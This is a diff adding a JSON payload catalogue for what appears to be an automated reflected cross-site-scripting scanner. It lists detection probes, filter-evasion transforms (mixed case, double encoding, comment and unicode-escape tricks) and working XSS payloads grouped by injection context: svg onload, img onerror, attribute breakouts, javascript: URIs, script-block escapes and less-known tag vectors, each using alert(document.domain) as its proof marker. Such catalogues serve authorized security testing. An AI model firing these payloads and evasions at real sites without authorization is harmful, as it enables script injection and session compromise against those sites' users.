@@ -1,0 +1,794 @@
+{
+  "version": 1,
+  "token_variable": "token",
+  "emitters": ["console", "window", "dialog", "error", "template", "uri", "constructed"],
+  "transforms": [
+    {"id": "none", "description": "Send the representative payload unchanged."},
+    {"id": "url_component", "description": "Percent-encode the whole payload."},
+    {"id": "double_url", "description": "Percent-encode the payload twice."},
+    {"id": "html_entity", "description": "Replace < > \" ' with decimal HTML entities."},
+    {"id": "zero_padded_entity", "description": "Replace < > \" ' with zero-padded numeric entities."},
+    {"id": "mixed_case", "description": "Alternate the case of ASCII letters to defeat naive keyword filters."},
+    {"id": "js_comment_insert", "description": "Insert /**/ before each dot so property access survives token filters."},
+    {"id": "js_unicode_identifier", "description": "Escape the leading letter of known global identifiers as \\uXXXX."},
+    {"id": "js_template_call", "description": "Rewrite console.log(...) style calls to no-parentheses template calls."}
+  ],
+  "detection_probes": [
+    {
+      "probe_id": "marker_probe",
+      "family": "detection",
+      "purpose": "Confirm whether a unique marker is reflected.",
+      "template": "im-{token}"
+    },
+    {
+      "probe_id": "html_text_inert_structure_probe",
+      "family": "detection",
+      "purpose": "Check whether inert HTML-like structure survives encoding or sanitization.",
+      "template": "im-{token}<im-x data-im=\"{token}\">safe</im-x>"
+    },
+    {
+      "probe_id": "attribute_boundary_probe",
+      "family": "detection",
+      "purpose": "Check attribute quote handling with non-executable delimiters.",
+      "template": "im-{token}\" data-im=\"{token}\" x=\"safe"
+    },
+    {
+      "probe_id": "javascript_string_boundary_probe",
+      "family": "detection",
+      "purpose": "Check JavaScript string escaping without executing code.",
+      "template": "im-{token}'\";/*{token}*/"
+    },
+    {
+      "probe_id": "url_encoding_probe",
+      "family": "detection",
+      "purpose": "Check URL encoding behavior with a safe delimiter marker.",
+      "template": "im-{token}/safe?im={token}"
+    }
+  ],
+  "families": [
+    {
+      "id": "html_text_simple_tag",
+      "name": "HTML text / simple tag injection",
+      "contexts": ["HTML_TEXT", "UNKNOWN"],
+      "preconditions": ["The input is reflected into normal HTML text where a new tag is parsed."],
+      "priority": 10,
+      "deferred": false,
+      "when_to_try": "Reflection sits directly in HTML text and no tag is filtered.",
+      "when_to_stop": "A tag executes, or tags are stripped from the response.",
+      "transforms": ["none", "html_entity", "zero_padded_entity", "mixed_case", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.1",
+      "representatives": [
+        {
+          "id": "html_text_svg_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<svg onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "html_text_img_onerror_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<img src=x onerror=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "html_attribute_inline",
+      "name": "HTML attribute / inline injection",
+      "contexts": ["HTML_ATTRIBUTE"],
+      "preconditions": ["Reflection sits inside an attribute value and quotes can be closed."],
+      "priority": 20,
+      "deferred": false,
+      "when_to_try": "Reflection is inside a quoted attribute and event attributes are not stripped.",
+      "when_to_stop": "An injected event attribute executes, or on* attributes are removed.",
+      "transforms": ["none", "html_entity", "mixed_case", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.3",
+      "representatives": [
+        {
+          "id": "attr_breakout_mouseover_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "\" onmouseover=alert(document.domain) x=\"",
+          "requires_interaction": true,
+          "browser_events": ["mouseover"],
+          "order": 1
+        },
+        {
+          "id": "attr_breakout_autofocus_onfocus_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "\" autofocus onfocus=alert(document.domain) x=\"",
+          "requires_interaction": true,
+          "browser_events": ["focus"],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "event_handler",
+      "name": "Event handler payloads",
+      "contexts": ["HTML_TEXT", "HTML_ATTRIBUTE"],
+      "preconditions": ["script elements are blocked but handler attributes are allowed."],
+      "priority": 30,
+      "deferred": false,
+      "when_to_try": "Script tags are filtered while tag attributes survive.",
+      "when_to_stop": "A handler fires, or event attributes are stripped.",
+      "transforms": ["none", "mixed_case", "html_entity", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.6",
+      "representatives": [
+        {
+          "id": "event_svg_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<svg onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "event_img_onerror_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<img src=x onerror=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "url_source_attribute",
+      "name": "URL / source attribute injection",
+      "contexts": ["URL", "HTML_ATTRIBUTE"],
+      "preconditions": ["Reflection sits inside href, src, action, data, formaction or srcdoc."],
+      "priority": 40,
+      "deferred": false,
+      "when_to_try": "Reflection is in a URL-like attribute and the scheme is not filtered.",
+      "when_to_stop": "A javascript: or data: navigation executes, or dangerous schemes are blocked.",
+      "transforms": ["none", "url_component", "double_url", "html_entity", "mixed_case"],
+      "source": "plan/blog_xss_ahihi.md#2.4",
+      "representatives": [
+        {
+          "id": "url_javascript_uri_console",
+          "emitter": "uri",
+          "expected_signal": "console_marker",
+          "payload_template": "javascript:alert(document.domain)",
+          "requires_interaction": true,
+          "browser_events": ["click"],
+          "order": 1
+        },
+        {
+          "id": "url_javascript_uri_window",
+          "emitter": "uri",
+          "expected_signal": "window_marker",
+          "payload_template": "javascript:alert(document.domain)",
+          "requires_interaction": true,
+          "browser_events": ["click"],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "script_tag",
+      "name": "Script tag payloads",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["script elements survive filtering."],
+      "priority": 50,
+      "deferred": false,
+      "when_to_try": "A real script element can be rendered from the reflection.",
+      "when_to_stop": "The script runs, or script tags are stripped.",
+      "transforms": ["none", "url_component", "double_url", "mixed_case"],
+      "source": "plan/blog_xss_ahihi.md#2.5",
+      "representatives": [
+        {
+          "id": "script_tag_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<script>alert(document.domain)</script>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "script_tag_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<script>alert(document.domain)</script>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "pseudo_handler_javascript_uri",
+      "name": "Pseudo-handler / javascript: URI payloads",
+      "contexts": ["HTML_ATTRIBUTE", "URL"],
+      "preconditions": ["Reflection lands in a clickable element and javascript: is allowed."],
+      "priority": 60,
+      "deferred": false,
+      "when_to_try": "The reflection can create an anchor or clickable sink.",
+      "when_to_stop": "The URI executes on interaction, or javascript: is blocked.",
+      "transforms": ["none", "url_component", "double_url", "mixed_case", "js_template_call"],
+      "source": "plan/blog_xss_ahihi.md#2.7",
+      "representatives": [
+        {
+          "id": "pseudo_href_javascript_console",
+          "emitter": "uri",
+          "expected_signal": "console_marker",
+          "payload_template": "<a href=\"javascript:alert(document.domain)\">x</a>",
+          "requires_interaction": true,
+          "browser_events": ["click"],
+          "order": 1
+        },
+        {
+          "id": "pseudo_href_javascript_template_console",
+          "emitter": "template",
+          "expected_signal": "console_marker",
+          "payload_template": "<a href=\"javascript:alert(document.domain)\">x</a>",
+          "requires_interaction": true,
+          "browser_events": ["click"],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "block_tag_breakout",
+      "name": "Block tag breakout",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["Reflection sits inside a raw-text block element: title, textarea, style, script, noscript, xmp or iframe."],
+      "priority": 70,
+      "deferred": false,
+      "when_to_try": "The marker renders inside a block tag that suppresses normal HTML parsing.",
+      "when_to_stop": "The block tag is closed and a payload executes, or the closing sequence is encoded.",
+      "transforms": ["none", "html_entity", "zero_padded_entity", "mixed_case", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.2",
+      "representatives": [
+        {
+          "id": "block_breakout_svg_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "</{closing_tag}><svg onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "block_breakout_img_onerror_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "</{closing_tag}><img src=x onerror=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "js_string_injection",
+      "name": "JavaScript string injection",
+      "contexts": ["JAVASCRIPT"],
+      "preconditions": ["Reflection is inside a JavaScript string literal."],
+      "priority": 80,
+      "deferred": false,
+      "when_to_try": "The marker appears between quotes inside a script block.",
+      "when_to_stop": "The string is closed and code runs, or quotes are escaped.",
+      "transforms": ["none", "js_comment_insert", "js_template_call", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.8",
+      "representatives": [
+        {
+          "id": "js_string_breakout_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "';alert(document.domain);//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "js_string_breakout_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "';alert(document.domain);//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "script_block_breakout",
+      "name": "Script block breakout",
+      "contexts": ["JAVASCRIPT", "HTML_TEXT"],
+      "preconditions": ["Reflection is inside a script block and the surrounding comment or expression can be escaped."],
+      "priority": 90,
+      "deferred": false,
+      "when_to_try": "The marker lands inside a script block but not inside a plain string.",
+      "when_to_stop": "Execution happens, or the escaping sequence is neutralised.",
+      "transforms": ["none", "js_comment_insert", "js_template_call", "mixed_case", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.11",
+      "representatives": [
+        {
+          "id": "script_block_comment_breakout_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "*/;alert(document.domain)//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "script_block_tag_breakout_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "</script><script>alert(document.domain)</script>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "js_escape_bypass",
+      "name": "JavaScript escape bypass",
+      "contexts": ["JAVASCRIPT"],
+      "preconditions": ["Quotes or backslashes are escaped by the application."],
+      "priority": 100,
+      "deferred": false,
+      "when_to_try": "A plain string breakout is escaped and a different escape sequence is needed.",
+      "when_to_stop": "Execution happens, or all escape sequences are neutralised.",
+      "transforms": ["none", "js_comment_insert", "js_template_call", "js_unicode_identifier", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.9",
+      "representatives": [
+        {
+          "id": "js_escape_backslash_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "\\';alert(document.domain);//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "js_escape_backtick_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "\\';alert(document.domain);//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "js_logical_block",
+      "name": "JavaScript logical block injection",
+      "contexts": ["JAVASCRIPT"],
+      "preconditions": ["Reflection sits inside a JavaScript expression or logical block."],
+      "priority": 110,
+      "deferred": false,
+      "when_to_try": "The marker appears as part of an expression rather than a string.",
+      "when_to_stop": "Execution happens, or the expression context is not reachable.",
+      "transforms": ["none", "js_comment_insert", "js_template_call", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.10",
+      "representatives": [
+        {
+          "id": "js_logical_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "1;alert(document.domain)//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "js_logical_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "1;alert(document.domain)//",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "multi_reflection",
+      "name": "Multi-reflection payloads",
+      "contexts": ["HTML_TEXT", "HTML_ATTRIBUTE", "JAVASCRIPT"],
+      "preconditions": ["The same input is reflected into more than one location."],
+      "priority": 120,
+      "deferred": false,
+      "when_to_try": "The marker appears in several contexts in the same response.",
+      "when_to_stop": "Any reflection executes, or all reflections are encoded.",
+      "transforms": ["none", "html_entity", "mixed_case", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.12",
+      "representatives": [
+        {
+          "id": "multi_reflection_js_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "'-alert(document.domain)-'",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "multi_reflection_tag_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "\"><svg onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "dom_insert",
+      "name": "DOM insert injection",
+      "contexts": ["HTML_TEXT", "UNKNOWN"],
+      "preconditions": ["A client-side sink writes the input through innerHTML, document.write or insertAdjacentHTML."],
+      "priority": 130,
+      "deferred": false,
+      "when_to_try": "The reflection is produced by client-side script rather than the server response.",
+      "when_to_stop": "The inserted markup executes, or the sink escapes HTML.",
+      "transforms": ["none", "html_entity", "mixed_case", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.13",
+      "representatives": [
+        {
+          "id": "dom_insert_img_onerror_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<img src=x onerror=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "dom_insert_svg_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<svg onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "dom_resource_request",
+      "name": "DOM resource request injection",
+      "contexts": ["URL", "UNKNOWN"],
+      "preconditions": ["The input flows into a resource URL sink such as script.src, img.src or link.href."],
+      "priority": 140,
+      "deferred": false,
+      "when_to_try": "Client-side code builds a resource URL from the input.",
+      "when_to_stop": "The resource sink executes, or the sink rejects the value.",
+      "transforms": ["none", "url_component", "double_url", "html_entity", "mixed_case"],
+      "source": "plan/blog_xss_ahihi.md#2.14",
+      "representatives": [
+        {
+          "id": "dom_resource_onerror_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "x onerror=alert(document.domain)",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "dom_resource_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "x onload=alert(document.domain)",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "iframe_src_setattribute",
+      "name": "iframe.src / setAttribute URL sink payloads",
+      "contexts": ["URL", "HTML_ATTRIBUTE"],
+      "preconditions": ["The input reaches iframe.src or a setAttribute('src', ...) call."],
+      "priority": 150,
+      "deferred": false,
+      "when_to_try": "A client-side URL sink feeds an iframe or similar element.",
+      "when_to_stop": "The frame executes the payload, or the scheme is restricted.",
+      "transforms": ["none", "url_component", "double_url", "html_entity"],
+      "source": "plan/blog_xss_ahihi.md#2.15",
+      "representatives": [
+        {
+          "id": "iframe_src_javascript_console",
+          "emitter": "uri",
+          "expected_signal": "console_marker",
+          "payload_template": "javascript:alert(document.domain)",
+          "requires_interaction": true,
+          "browser_events": ["click"],
+          "order": 1
+        },
+        {
+          "id": "iframe_srcdoc_svg_onload_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<iframe srcdoc=\"<svg onload=alert(document.domain)>\">",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "event_handler_less",
+      "name": "Event-handler-less vectors",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["Event handler attributes are blocked."],
+      "priority": 160,
+      "deferred": false,
+      "when_to_try": "on* attributes are filtered and a non-handler execution vector is needed.",
+      "when_to_stop": "A handler-free vector executes, or the element is stripped.",
+      "transforms": ["none", "html_entity", "url_component", "double_url"],
+      "source": "plan/blog_xss_ahihi.md#2.22",
+      "representatives": [
+        {
+          "id": "handlerless_iframe_srcdoc_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<iframe srcdoc=\"<script>alert(document.domain)</script>\">",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "handlerless_object_data_console",
+          "emitter": "uri",
+          "expected_signal": "console_marker",
+          "payload_template": "<object data=\"javascript:alert(document.domain)\">",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "agnostic_event_handler",
+      "name": "Agnostic event handler payloads",
+      "contexts": ["HTML_TEXT", "HTML_ATTRIBUTE"],
+      "preconditions": ["Common handler names such as onload and onerror are filtered."],
+      "priority": 170,
+      "deferred": false,
+      "when_to_try": "Popular handler names are blocked and a pointer or focus variant is needed.",
+      "when_to_stop": "A variant handler fires, or all on* attributes are stripped.",
+      "transforms": ["none", "mixed_case", "html_entity", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.23",
+      "representatives": [
+        {
+          "id": "agnostic_onpointerover_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<img src=x onpointerover=alert(document.domain)>",
+          "requires_interaction": true,
+          "browser_events": ["pointerover"],
+          "order": 1
+        },
+        {
+          "id": "agnostic_onfocus_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<input autofocus onfocus=alert(document.domain)>",
+          "requires_interaction": true,
+          "browser_events": ["focus"],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "body_page_level_event",
+      "name": "Body / page-level event payloads",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["The reflection can reach a body or page-level element."],
+      "priority": 180,
+      "deferred": false,
+      "when_to_try": "The reflection is in a region that can host a page-level handler.",
+      "when_to_stop": "A page-level handler fires, or the element is stripped.",
+      "transforms": ["none", "mixed_case", "html_entity", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.24",
+      "representatives": [
+        {
+          "id": "body_onpageshow_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<body onpageshow=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "body_onload_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<body onload=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "less_known_tags",
+      "name": "Less-known HTML tag payloads",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["script, img and svg are blocked and a rarer tag is needed."],
+      "priority": 190,
+      "deferred": false,
+      "when_to_try": "Familiar tag names are filtered out of the response.",
+      "when_to_stop": "A less-known tag executes, or all event attributes are removed.",
+      "transforms": ["none", "mixed_case", "html_entity", "url_component"],
+      "source": "plan/blog_xss_ahihi.md#2.26",
+      "representatives": [
+        {
+          "id": "less_known_details_ontoggle_console",
+          "emitter": "console",
+          "expected_signal": "console_marker",
+          "payload_template": "<details open ontoggle=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "less_known_marquee_onstart_window",
+          "emitter": "window",
+          "expected_signal": "window_marker",
+          "payload_template": "<marquee onstart=alert(document.domain)>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "encoded_error",
+      "name": "Error-handling / encoded error payloads",
+      "contexts": ["HTML_TEXT", "HTML_ATTRIBUTE", "JAVASCRIPT"],
+      "preconditions": ["The payload is delivered encoded and execution is reached through the error path."],
+      "priority": 200,
+      "deferred": false,
+      "when_to_try": "Direct execution is filtered and an error-triggered path is available.",
+      "when_to_stop": "The error path executes the marker, or the throw is neutralised.",
+      "transforms": ["none", "js_comment_insert", "js_template_call", "url_component", "double_url", "mixed_case"],
+      "source": "plan/blog_xss_ahihi.md#2.28",
+      "representatives": [
+        {
+          "id": "error_throw_window",
+          "emitter": "error",
+          "expected_signal": "window_marker",
+          "payload_template": "<script>window.onerror=()=>alert(document.domain);throw 1</script>",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 1
+        },
+        {
+          "id": "error_throw_console",
+          "emitter": "error",
+          "expected_signal": "console_marker",
+          "payload_template": "<svg onload=\"window.onerror=()=>alert(document.domain);throw 1\">",
+          "requires_interaction": false,
+          "browser_events": [],
+          "order": 2
+        }
+      ]
+    },
+    {
+      "id": "postmessage_dom",
+      "name": "postMessage DOM injection",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["A message event listener writes attacker-controlled data into a sink."],
+      "priority": 900,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a cross-window harness, out of the reflected-only v1 scope.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.16",
+      "representatives": []
+    },
+    {
+      "id": "file_upload",
+      "name": "File upload payloads",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["A stored file is rendered back as active content."],
+      "priority": 910,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a stored upload surface, out of the reflected-only v1 scope.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.17",
+      "representatives": []
+    },
+    {
+      "id": "xml_based_xss",
+      "name": "XML / XHTML XSS",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["The response is XML or XHTML and allows active markup."],
+      "priority": 920,
+      "deferred": true,
+      "when_to_try": "Deferred: out of the reflected HTML-only v1 scope.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.18",
+      "representatives": []
+    },
+    {
+      "id": "client_side_template_injection",
+      "name": "Client-side template injection",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["A client-side template engine evaluates the reflected expression."],
+      "priority": 930,
+      "deferred": true,
+      "when_to_try": "Deferred: requires a template-engine fingerprint step.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.19",
+      "representatives": []
+    },
+    {
+      "id": "crlf_header_xss",
+      "name": "CRLF / header-to-XSS payloads",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["A header value is reflected unsafely and CRLF is accepted."],
+      "priority": 940,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a response-header injection surface.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.20",
+      "representatives": []
+    },
+    {
+      "id": "mobile_specific_event",
+      "name": "Mobile-specific event payloads",
+      "contexts": ["HTML_TEXT"],
+      "preconditions": ["Execution depends on mobile touch events."],
+      "priority": 950,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a mobile device emulation profile.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.25",
+      "representatives": []
+    },
+    {
+      "id": "second_order",
+      "name": "Second-order payloads",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["The payload is stored and rendered by a later request."],
+      "priority": 960,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a stored second-order flow.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.27",
+      "representatives": []
+    },
+    {
+      "id": "stored_render_surface",
+      "name": "Stored-XSS render surface payloads",
+      "contexts": ["UNKNOWN"],
+      "preconditions": ["A stored value is rendered on a second surface."],
+      "priority": 970,
+      "deferred": true,
+      "when_to_try": "Deferred: needs a two-account stored flow.",
+      "when_to_stop": "Deferred.",
+      "transforms": ["none"],
+      "source": "plan/blog_xss_ahihi.md#2.30",
+      "representatives": []
+    }
+  ]
+}
